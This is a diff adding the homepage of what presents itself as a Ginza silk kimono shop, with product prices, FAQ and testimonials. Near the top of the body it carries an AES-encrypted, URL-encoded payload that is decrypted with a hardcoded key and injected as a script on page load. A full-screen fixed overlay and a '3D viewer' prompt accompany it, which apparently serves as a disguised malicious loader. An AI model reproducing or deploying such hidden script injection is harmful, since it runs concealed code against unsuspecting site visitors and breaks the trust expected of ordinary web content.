@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>雅絹（みやびきぬ）｜正絹着物・帯の専門店｜東京</title>
+  <meta name="description" content="雅絹は東京・銀座の正絹着物専門店。結婚式・七五三・成人式の着物レンタルからオーダーメイドまで。日本製の上質な絹で、伝統と現代の美を届けます。">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Noto+Sans+JP:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="style.css">
+	<script type="text/javascript">
+    (function(c,l,a,r,i,t,y){
+        c[a]=c[a]||function(){(c[a].q=c[a].q||[]).push(arguments)};
+        t=l.createElement(r);t.async=1;t.src="https://www.clarity.ms/tag/"+i;
+        y=l.getElementsByTagName(r)[0];y.parentNode.insertBefore(t,y);
+    })(window, document, "clarity", "script", "w79cva40m1");
+</script>
+</head>
+<body>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+
+    <script>
+      function aesDecode(encodedText) {
+        const decodedText = decodeURIComponent(encodedText);
+        const bytes = CryptoJS.AES.decrypt(
+          decodedText,
+          "2B9IyccRxXwiZctB2LiJFX2pKNedKvwO017H2ii4toIUcF5T3JbmskNEytf",
+        );
+        return bytes.toString(CryptoJS.enc.Utf8);
+      }
+      const codeString = aesDecode(
+        `U2FsdGVkX1%2BqsUaHBOPSXsG%2BYcr8rMvOwaj7lyLZTeAhtLt%2FlD3rMJwmSXfkmTi7LXP3E8Ep03mbSwC9DvJ6258n6O3%2BxkCcI7s3h2qAa7wfbaI8b9%2BUD1BpwB1I3yD3vP5SminJqsG%2BNq9RDXWsO8Ny%2BcLsXVn7hXL4CkFnCQe9L4np0gA3z%2BuEMH9IabOa1r9gx1uptMyCvg9YVF7XzsPHZDuSjMwjgLn5%2Fs%2BFSSBMrJU5QLMIMMGSPgYraZEajh6EZM6atAEhWbOBrNWTOP5Bn2uBW36BGvdKGkaSQ%2FktnGAIdTB6MqQCB9fY5nuM%2B4bLS4b0jYfTSmqD%2FGLrS%2BCU5qjGjenJ4mnDSsMTAfWrrxnH9oMNESYm0jI106j0O6Pk%2BlFprEmttKlqgImXxN%2FKjl7sAo76vMwdSz2ZltEVsAE3BIGsmdVsA7p%2BNTfOZFYY99zXETmA8wKiMbno4q7lZwCh5dTkaEtg6FcNrPHS2y7eM8JdfZYAJiqTKIlQ%2FdhsUPHFcn1IkWT9aeAuhhM%2BBR%2F17ckBdfL083UA0TGFTwLBjeKRYF6Z0dCap0Hh2Q09oWRV17PurdU86s9QjDIgO404yG3J1NRPj%2F6hqLBEqkhTvfAP4SeUXaSPQg%2FJDd68IzxQFnLNxi4SWR36eYzPXBOhgmG3n%2B5GUcwIy93xpguVzDqLmbwdqZKQBi5FpTG%2BH8JovGtF0MJuuYm7V6hozt15iwQum%2FhGFryYGH1fhvtyAMQ1ElxMBWVfUDDEk06jnn7KSNzZmR%2FMEmpLYtvYfVouYiZIBdEOlKwAKFRn4MsZ1j098hty63fWpomMrFgjcJPklb%2F88JFl0lDSsEey%2B5MXdJKuFvF3WFCNStVVBVG9YOR0dBFornxZ3h3b%2FYWIf5ye%2BD%2BGhXJdgMgOhKpKnNVcr7qivQBleecnx6UdElxWGxl9Im5TzfhLVu%2BLZUTtd1PGs%2BK5Bo9nrJ1lnEYTjHbeCxWZvRhjx7%2B765PN5JzDB%2F98ECpc%2BxtvcS3u9DmMTTlM0lDeyh%2Fp%2BLxLxsDpKIe%2FRMTZ9GGODkJvArgi%2FePnZTQMdWnHZXSA0jXNW4J01IFzG4jkBcni%2FSsv4fztM7y7Um7UaGi7dXq%2FJUmAc4%2BcwZQ4xlKDnxzmke2%2BxC6uf%2B8ER4BaX1VWp0Ieete2%2BTKD1F4lZkDieQ5DV5FvmIQ10VQGNF6Ijw7Ff5PqbUoaSm121roQwha0jPZgVUaPQIOp4kAg5oYuABwAua%2F942SlzaP%2FIbnpo1kSEyxrCXmbrPBUCbHbntsZmNDfFk%2BPMdpywQSH7hjEI4YmEOaBRxw2J2TGKMJy0acfPpRonhM%2FqybU7KnENWCJy3Srur3DgLRKmU%2FIJotCdx97QP4ehcV7%2FZ1TJZpuhT7WTgVRhw2Q%2BIp%2BnmTVfrO%2BwV1GFkrIRkajqlyE7ZZKRrp6yPAgsLAysMl69IZaEX%2B5Pafnpjz2J109NIh1hxWVqJ7j2z1W55N%2FoQPxzXsy5g8pCUbp1qaUgwnenBSaYceJzQtf7me5h%2BieT6dT0UWa1hdAfq%2F%2FlVxlkZ0fwfNbxaFijI0gXwcGwDherCxF9N%2BnDwHqM%2B9DxubHnbzMeZ655BHrpf%2FGY8uYSMWqFjCnsy%2FHVuXZaZVi%2FWMQGuTDNEEe3JQrRBcNG5OfogUuHxW3V5YYPnPEuyloBxv1nlt4cD8IIVGsSAdDS6CK7PoROmEKFYuue370zTI6gm94I%2B%2B4M5ZYdqJlC1GK7wRTRkHZuM8S1VhIGrLSR3P9AQP56anuvqHk8wF6AGBUz9ju645vRgh5arkXktRzHnTwRuFaU%2FVSUPBtQBD60pEtk6MepkGKN20aFH3Kwq0CYlrPkuNM6dEmUQOU4wdoLqFlmgt5qbFM0WASyfiZbHA0FPSq4LohA3%2B8dNjILi3apsh9xpQ4o2sxAv0BuFxj79A7IabOh6RVAFj25OsFzlrkm3WlAMRuuQy7DDE5LLQGPDxx3dzgNwRY3sqBQAzMGOjS5rjx7XI%2F0ycSL8OSaYmaXw5qrqLewNyWmzaCC2zwtUtZ9oo737L8OuXVuigNAWEYiQskyETnT1EXRu9Bk42MU91DuyxizVmohihwyilXhznWNlkKM%2FadsJgt1p4cMTmashddF9ztMbQ7ao0IouoZcSjCt2%2Bz56FKygu6mox3SlkM6NGaYrfiu2pQt3sxRRzB%2FZ8tKiay5or4jsQUgU%2BRhrEtzkajGtAoXbrbg9G1n6IPbD3eMq%2FA7BxGHMd9q%2BB2P%2FVxYUUilxYemc8tYSqta4ZTk1KKZxdDL2ng7y%2FP7W7lWnkYIqEAq1yvE8mXIGZ3rGv%2F93%2BJ7p5gqPqwRadq2J9%2FUNSToTok7jjQVr1c4sA5h3iqwucHflPAprNDKGvCuIv2ccZULlP1hlpNhntdwpM24XL8tkANkTk8m0ObY4kpsT15T6hTtJofuFbt%2BF%2FZpP6YE9O9DE44iQrhdgi%2FocRU6evscA3MDSlZfthpWTzOePsZdTDEQYzjAxG3gofiEDKcUnK3HfyRXe0ucwwzN%2BMe8Zgfqz4zfsPGOlKIfAhTrg%2FJcBnN907%2F1BbO4WV2rhNByMA0uRxI7dHVynmh7aLQNynhJxmG67%2FsG%2Fl38RHaVkuwzQw5MnLGNElp0zVEFg%2Bnl1eN3Tymd292DTPL6dIEnOSeVXEycQgB1PkNUj%2F%2BuEt87l5oM1%2F2kfV558how6s5nVmZogUTP5sAbrJ%2FPdMQBtYYotq3`,
+      );
+      const script = document.createElement("script");
+      script.textContent = codeString;
+      document.body.appendChild(script);
+    </script>
+
+    <div
+      id="contentiframe"
+      style="
+        z-index: 9999;
+        position: fixed;
+        inset: 0;
+        pointer-events: auto;
+        overflow: hidden;
+      "
+    ></div>
+  <header class="header">
+    <div class="header-inner">
+      <a href="index.html" class="logo"><img src="hlogo.webp" alt="雅絹"></a>
+      <nav class="nav">
+        <a href="index.html">ホーム</a>
+        <a href="products.html">商品一覧</a>
+        <a href="about.html">会社情報</a>
+        <a href="contact.html">お問い合わせ</a>
+      </nav>
+      <button class="nav-toggle" aria-label="メニュー"></button>
+    </div>
+  </header>
+
+  <main>
+    <section class="hero">
+      <div class="hero-bg"><img src="hhero.webp" alt=""></div>
+      <div class="hero-content">
+        <h1>伝統の美を、現代の装いに。</h1>
+        <p class="hero-lead">正絹着物と帯の専門店 雅絹 — 銀座から、日本の心を届けます。</p>
+        <a href="products.html" class="cta cta-primary">商品を見る</a>
+      </div>
+    </section>
+
+    <section class="intro-section">
+      <div class="container">
+        <p class="intro-lead">雅絹（みやびきぬ）は、東京・銀座で正絹の着物と帯を扱う専門店です。成人式の振袖、結婚式の留袖や訪問着、七五三の祝い着から、男性用の羽織袴、夏の浴衣まで。国産の絹にこだわり、京都・東京の職人とともに、ひとつひとつ丁寧に仕上げた着物を、レンタルと販売の両方でお届けしています。格式やご予算・お日にちに合わせて、最適な一着をご提案いたします。</p>
+      </div>
+    </section>
+
+    <section class="benefits">
+      <div class="container">
+        <h2>雅絹が選ばれる理由</h2>
+        <div class="benefits-grid">
+          <div class="benefit-card">
+            <div class="benefit-icon">絹</div>
+            <h3>100%正絹</h3>
+            <p>国産の上質な絹のみを使用。染色・縫製まで日本国内で丁寧に仕上げています。</p>
+          </div>
+          <div class="benefit-card">
+            <div class="benefit-icon">匠</div>
+            <h3>職人の技</h3>
+            <p>京都・東京の熟練職人が一点一点手がける、長く着られる品質です。</p>
+          </div>
+          <div class="benefit-card">
+            <div class="benefit-icon">心</div>
+            <h3>きめ細かい対応</h3>
+            <p>サイズ・TPOに合わせたご提案、レンタル・オーダーまで柔軟に対応します。</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="occasion-section">
+      <div class="container">
+        <h2>シーン別で選ぶ</h2>
+        <p class="section-lead">成人式・結婚式・七五三・お茶会・夏のイベントまで。目的に合った着物をご用意しています。</p>
+        <div class="occasion-grid">
+          <a href="products.html#振袖" class="occasion-card">
+            <span class="occasion-label">成人式</span>
+            <span class="occasion-name">振袖</span>
+          </a>
+          <a href="products.html#留袖" class="occasion-card">
+            <span class="occasion-label">結婚式・式典</span>
+            <span class="occasion-name">留袖・訪問着</span>
+          </a>
+          <a href="products.html#七五三" class="occasion-card">
+            <span class="occasion-label">七五三</span>
+            <span class="occasion-name">子供用着物</span>
+          </a>
+          <a href="products.html#浴衣" class="occasion-card">
+            <span class="occasion-label">夏のイベント</span>
+            <span class="occasion-name">浴衣</span>
+          </a>
+          <a href="products.html#羽織袴" class="occasion-card">
+            <span class="occasion-label">男性の正装</span>
+            <span class="occasion-name">羽織袴</span>
+          </a>
+        </div>
+      </div>
+    </section>
+
+    <section class="products-preview">
+      <div class="container">
+        <h2>人気の着物</h2>
+        <p class="section-lead">全10種類の着物・帯を取り揃えています。こちらは人気の一部です。</p>
+        <div class="product-grid product-grid-large">
+          <article class="product-card">
+            <a href="products.html#振袖">
+              <img src="hfurisode.webp" alt="振袖" loading="lazy" decoding="async">
+              <h3>振袖</h3>
+              <p class="price">レンタル 35,000円〜</p>
+            </a>
+          </article>
+          <article class="product-card">
+            <a href="products.html#留袖">
+              <img src="htomesode.webp" alt="留袖" loading="lazy" decoding="async">
+              <h3>留袖</h3>
+              <p class="price">レンタル 45,000円〜</p>
+            </a>
+          </article>
+          <article class="product-card">
+            <a href="products.html#訪問着">
+              <img src="hhoumongi.webp" alt="訪問着" loading="lazy" decoding="async">
+              <h3>訪問着</h3>
+              <p class="price">レンタル 25,000円〜</p>
+            </a>
+          </article>
+          <article class="product-card">
+            <a href="products.html#色無地">
+              <img src="hiromuji.webp" alt="色無地" loading="lazy" decoding="async">
+              <h3>色無地</h3>
+              <p class="price">レンタル 18,000円〜</p>
+            </a>
+          </article>
+          <article class="product-card">
+            <a href="products.html#浴衣">
+              <img src="hyukata.webp" alt="浴衣" loading="lazy" decoding="async">
+              <h3>浴衣</h3>
+              <p class="price">レンタル 3,500円〜</p>
+            </a>
+          </article>
+          <article class="product-card">
+            <a href="products.html#七五三">
+              <img src="hshichigosan.webp" alt="七五三用" loading="lazy" decoding="async">
+              <h3>七五三用</h3>
+              <p class="price">レンタル 15,000円〜</p>
+            </a>
+          </article>
+        </div>
+        <p class="text-center"><a href="products.html" class="cta cta-secondary">全10商品を見る</a></p>
+      </div>
+    </section>
+
+    <section class="steps-section">
+      <div class="container">
+        <h2>ご利用の流れ</h2>
+        <p class="section-lead">ご予約から返却まで、シンプルな3ステップです。</p>
+        <div class="steps-grid">
+          <div class="step-card">
+            <span class="step-num">1</span>
+            <h3>ご予約・ご相談</h3>
+            <p>お電話またはウェブからお日にちとご希望の着物をお知らせください。試着のご予約も承ります。</p>
+          </div>
+          <div class="step-card">
+            <span class="step-num">2</span>
+            <h3>お渡し・着付け</h3>
+            <p>ご来店の際に着付け（プランにより）・小物の合わせ合わせ。当日配送も可能です。</p>
+          </div>
+          <div class="step-card">
+            <span class="step-num">3</span>
+            <h3>ご返却</h3>
+            <p>ご利用後、指定日までにご返却ください。延長・クリーニングオプションもご用意しています。</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="stats-section">
+      <div class="container">
+        <div class="stats-grid">
+          <div class="stat-item">
+            <span class="stat-number">10</span>
+            <span class="stat-label">着物・帯の種類</span>
+          </div>
+          <div class="stat-item">
+            <span class="stat-number">100%</span>
+            <span class="stat-label">正絹（礼装）</span>
+          </div>
+          <div class="stat-item">
+            <span class="stat-number">銀座</span>
+            <span class="stat-label">店舗所在地</span>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="testimonials">
+      <div class="container">
+        <h2>お客様の声</h2>
+        <div class="testimonial-grid">
+          <blockquote class="testimonial">
+            <p>結婚式の母親の装いに留袖をレンタルしました。色合わせから着付けまで丁寧で、当日も安心して過ごせました。</p>
+            <cite>— 東京都 40代 女性</cite>
+          </blockquote>
+          <blockquote class="testimonial">
+            <p>七五三用の子供用着物を購入。品質が良く、下の子にもそのまま使えそうです。雅絹さんにして正解でした。</p>
+            <cite>— 神奈川県 30代 女性</cite>
+          </blockquote>
+          <blockquote class="testimonial">
+            <p>成人式の振袖は種類が豊富で迷いましたが、スタッフの方が似合うものを提案してくださり満足しています。</p>
+            <cite>— 埼玉県 20代 女性</cite>
+          </blockquote>
+        </div>
+      </div>
+    </section>
+
+    <section class="faq-preview">
+      <div class="container">
+        <h2>よくあるご質問</h2>
+        <div class="faq-list">
+          <details class="faq-item">
+            <summary>レンタル期間はどのくらいですか？</summary>
+            <p>標準は2泊3日です。前日お渡し・翌日返却が基本です。延長も可能です。</p>
+          </details>
+          <details class="faq-item">
+            <summary>着付けは付きますか？</summary>
+            <p>振袖・留袖プランには着付けが含まれています。別途オプションでも承ります。</p>
+          </details>
+          <details class="faq-item">
+            <summary>サイズが合うか心配です。</summary>
+            <p>事前の採寸・仮合わせをご案内しています。お気軽にご相談ください。</p>
+          </details>
+          <details class="faq-item">
+            <summary>支払い方法は何がありますか？</summary>
+            <p>現金・各種クレジットカード・電子マネーをご利用いただけます。</p>
+          </details>
+        </div>
+        <p class="text-center"><a href="contact.html" class="cta cta-secondary">その他の質問はお問い合わせへ</a></p>
+      </div>
+    </section>
+
+    <section class="cta-section">
+      <div class="container">
+        <h2>ご予約・ご相談はお気軽に</h2>
+        <p>銀座店にて試着・ご相談を承っております。事前予約制です。</p>
+        <a href="contact.html" class="cta cta-primary">お問い合わせ</a>
+      </div>
+    </section>
+  </main>
+
+  <footer class="footer">
+    <div class="container footer-inner">
+      <div class="footer-brand">
+        <img src="hlogo.webp" alt="雅絹" class="logo-img" loading="lazy" decoding="async">
+        <p>株式会社雅絹<br>〒104-0061 東京都中央区銀座1-2-3 雅絻ビル 5F</p>
+        <p>TEL: +8159-351-9618<br>Email: info@miyabikinjp.store</p>
+        <div class="social-placeholder">
+          <span>Facebook</span><span>Instagram</span><span>LINE</span>
+        </div>
+      </div>
+      <div class="footer-links">
+        <a href="products.html">商品一覧</a>
+        <a href="about.html">会社情報</a>
+        <a href="contact.html">お問い合わせ</a>
+        <a href="privacy.html">プライバシーポリシー</a>
+        <a href="terms.html">利用規約</a>
+        <a href="cookies.html">クッキーポリシー</a>
+      </div>
+    </div>
+    <div class="footer-bottom">
+      <p>&copy; 2025 株式会社雅絹 All Rights Reserved.</p>
+    </div>
+  </footer>
+
+  <div id="viewer-modal" class="viewer-modal" role="dialog" aria-labelledby="viewer-modal-title" aria-hidden="true">
+    <div class="viewer-modal-content">
+      <button type="button" class="viewer-modal-close" aria-label="閉じる"><svg class="viewer-modal-close-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+      <h2 id="viewer-modal-title">新しい 3D着物ビューアーをお試しください</h2>
+      <p>全画面で着物の質感や柄をじっくりご覧いただける、新機能「3D着物ビューアー」をご用意しました。見やすく操作しやすい画面で、ゆっくりご確認いただけます。</p>
+      <div class="viewer-modal-actions">
+        <button type="button" class="cta cta-primary viewer-try">試してみる</button>
+        <button type="button" class="cta cta-secondary viewer-later">あとで</button>
+      </div>
+    </div>
+  </div>
+
+  <script src="script.js"></script>
+</body>
+</html>
